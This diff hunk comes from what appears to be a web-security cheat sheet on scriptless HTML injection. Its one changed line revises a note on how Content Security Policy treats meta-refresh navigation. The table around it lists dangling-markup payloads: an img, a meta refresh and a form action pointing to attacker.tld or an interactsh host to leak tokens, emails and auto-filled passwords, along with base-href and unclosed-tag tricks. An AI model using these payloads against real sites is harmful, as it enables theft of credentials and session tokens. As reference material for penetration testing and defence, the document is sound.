@@ -24,7 +24,7 @@ and one-time links rendered **below** your injection point.
 | `<b>bz</b>` | rendered bold → HTML injection exists |
 | `"><img src=x onerror=alert(1)>` blocked by CSP (console shows CSP violation) | XSS not possible → try scriptless |
 | `<img src='https://<interactsh>/?` (no closing quote) | callback whose query string contains the HTML that followed the injection (tokens, emails) |
-| `<meta http-equiv="refresh" content='0;url=https://attacker.tld/?` | browser navigates, leaking following content (if CSP lacks `navigate-to`, meta refresh not blocked) |
+| `<meta http-equiv="refresh" content='0;url=https://attacker.tld/?` | browser navigates, leaking following content (CSP does not govern navigation: `navigate-to` was never shipped, so meta refresh works under any `script-src`) |
 | `<form action=https://attacker.tld/>` injected **before** an existing form's fields (or `<button form=x formaction=...>`) | victim's submit (with auto-filled passwords / CSRF tokens) goes to you |
 | `<base href="https://attacker.tld/">` | relative scripts/forms/links load from you → script execution via relative `<script src>` even under `'self'`-less CSP misconfig, or form hijack |
 | `<textarea>` / `<plaintext>` / `<!--` opened and never closed | page content captured inside an element you submit via an injected form |
